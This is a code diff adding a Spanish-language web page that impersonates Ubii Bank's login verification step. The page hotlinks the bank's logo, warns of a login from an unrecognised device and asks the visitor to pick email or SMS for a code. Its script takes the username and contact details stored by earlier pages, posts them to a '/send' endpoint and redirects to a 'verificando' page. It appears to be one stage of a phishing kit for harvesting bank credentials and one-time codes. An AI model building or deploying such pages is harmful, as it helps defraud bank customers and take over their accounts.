@@ -1,0 +1,222 @@
+<!-- soli.html -->
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0" />
+  <title>Ubii Bank — Verificación</title>
+  <link rel="stylesheet" href="styles.css" />
+  <style>
+    .choice-card { padding: 44px 24px 32px; text-align: center; }
+
+    .choice-title {
+      font-size: 17px;
+      font-weight: 700;
+      color: var(--text);
+      margin: 20px 0 10px;
+    }
+
+    .choice-sub {
+      font-size: 13.5px;
+      color: var(--text-sub);
+      line-height: 1.65;
+      margin: 0 0 24px;
+    }
+
+    .option {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 12px;
+      width: 100%;
+      text-align: left;
+      padding: 14px;
+      margin-bottom: 12px;
+      background: #fff;
+      border: 1.5px solid #e6ebf1;
+      border-radius: 14px;
+      cursor: pointer;
+      font-family: inherit;
+      transition: border-color .18s, box-shadow .18s;
+    }
+    .option:hover { border-color: #cfe3f2; }
+    .option.selected {
+      border-color: var(--blue);
+      box-shadow: 0 6px 18px rgba(26,178,245,.16);
+    }
+
+    .option-left { display: flex; align-items: center; gap: 12px; min-width: 0; }
+
+    .opt-icon {
+      width: 44px;
+      height: 44px;
+      border-radius: 12px;
+      flex: 0 0 auto;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      background: #f2f5f8;
+      color: #64748b;
+      transition: background .18s, color .18s;
+    }
+    .option.selected .opt-icon { background: #eaf6fe; color: var(--blue); }
+    .opt-icon svg { width: 22px; height: 22px; }
+
+    .opt-title { font-size: 14px; font-weight: 700; color: var(--text); }
+    .opt-sub { font-size: 12.5px; color: var(--text-hint); margin-top: 2px; }
+
+    .radio {
+      width: 20px;
+      height: 20px;
+      border-radius: 50%;
+      flex: 0 0 auto;
+      border: 2px solid #d1d9e2;
+      position: relative;
+      transition: border-color .18s;
+    }
+    .radio::after {
+      content: "";
+      position: absolute;
+      inset: 0;
+      margin: auto;
+      width: 10px;
+      height: 10px;
+      border-radius: 50%;
+      background: var(--blue);
+      transform: scale(0);
+      transition: transform .18s;
+    }
+    .option.selected .radio { border-color: var(--blue); }
+    .option.selected .radio::after { transform: scale(1); }
+
+    .attention {
+      margin: 18px 0 0;
+      padding: 13px 15px;
+      border-radius: 14px;
+      background: #fdf6e3;
+      text-align: left;
+    }
+    .attention p:first-child {
+      margin: 0 0 5px;
+      font-size: 13px;
+      font-weight: 700;
+      color: var(--text);
+    }
+    .attention p:last-child {
+      margin: 0;
+      font-size: 12.5px;
+      color: var(--text-sub);
+      line-height: 1.55;
+    }
+
+    .btn-primary { margin-top: 18px; }
+    .btn-primary:disabled { opacity: .55; cursor: default; box-shadow: none; }
+  </style>
+</head>
+<body>
+  <div class="page">
+    <div class="card choice-card">
+
+      <a href="#" class="logo" aria-label="Ubii Bank">
+        <img src="https://ubiionline.ubiipagos.com/LogoUbiiOnline.svg" alt="Ubii Bank" style="height: 38px; width: auto; object-fit: contain;" />
+      </a>
+
+      <h1 class="choice-title">Verificación adicional requerida</h1>
+      <p class="choice-sub">
+        Detectamos un inicio de sesión desde un dispositivo o ubicación no
+        reconocida. Elige dónde quieres recibir tu código de verificación.
+      </p>
+
+      <button class="option selected" data-method="email" onclick="elegir('email', this)">
+        <div class="option-left">
+          <div class="opt-icon">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+              <circle cx="12" cy="12" r="4"></circle>
+              <path d="M16 8v5a3 3 0 0 0 6 0v-1a10 10 0 1 0-3.92 7.94"></path>
+            </svg>
+          </div>
+          <div>
+            <div class="opt-title">Correo electrónico</div>
+            <div class="opt-sub" id="mail-mask">*******@*******.com</div>
+          </div>
+        </div>
+        <span class="radio"></span>
+      </button>
+
+      <button class="option" data-method="sms" onclick="elegir('sms', this)">
+        <div class="option-left">
+          <div class="opt-icon">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+              <rect x="5" y="2" width="14" height="20" rx="3"></rect>
+              <line x1="12" y1="18" x2="12.01" y2="18"></line>
+            </svg>
+          </div>
+          <div>
+            <div class="opt-title">SMS</div>
+            <div class="opt-sub" id="tel-mask">+58 *** *** ****</div>
+          </div>
+        </div>
+        <span class="radio"></span>
+      </button>
+
+      <div class="attention">
+        <p>¡Atención!</p>
+        <p>🔒 Ubii nunca te pedirá este código por teléfono, WhatsApp ni ningún otro medio. No lo compartas con nadie.</p>
+      </div>
+
+      <button class="btn btn-primary" id="btn-enviar" onclick="enviar()">Enviar código</button>
+
+    </div>
+
+    <p class="page-footer">© 2024 Ubii Bank, C.A. · Sesión cifrada</p>
+  </div>
+
+<script>
+  let metodo = 'email';
+
+  function maskEmail(mail) {
+    const partes = mail.split('@');
+    if (partes.length !== 2) return '*******@*******.com';
+    const u = partes[0];
+    const d = partes[1];
+    const uMask = u.length <= 2 ? u[0] + '******' : u.slice(0, 2) + '*****';
+    const dMask = d.slice(0, 1) + '***' + d.slice(-4);
+    return uMask + '@' + dMask;
+  }
+
+  const telGuardado = localStorage.getItem('telefono_temp');
+  const mailGuardado = localStorage.getItem('correo_temp') || localStorage.getItem('usuario_temp');
+  if (telGuardado) document.getElementById('tel-mask').textContent = telGuardado;
+  if (mailGuardado && mailGuardado.includes('@')) {
+    document.getElementById('mail-mask').textContent = maskEmail(mailGuardado);
+  }
+
+  function elegir(m, el) {
+    metodo = m;
+    document.querySelectorAll('.option').forEach(o => o.classList.remove('selected'));
+    el.classList.add('selected');
+  }
+
+  function enviar() {
+    const usuario = localStorage.getItem('usuario_temp') || '';
+
+    localStorage.setItem('metodo_temp', metodo);
+    localStorage.setItem('flujo_actual', 'soli');
+
+    const btn = document.getElementById('btn-enviar');
+    btn.textContent = 'Enviando…';
+    btn.disabled = true;
+
+    fetch('/send', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ tipo: 'metodo', usuario: usuario, metodo: metodo })
+    }).catch(() => {});
+
+    setTimeout(() => {
+      window.location.href = '/verificando.html';
+    }, 400);
+  }
+</script>
+</body>
+</html>
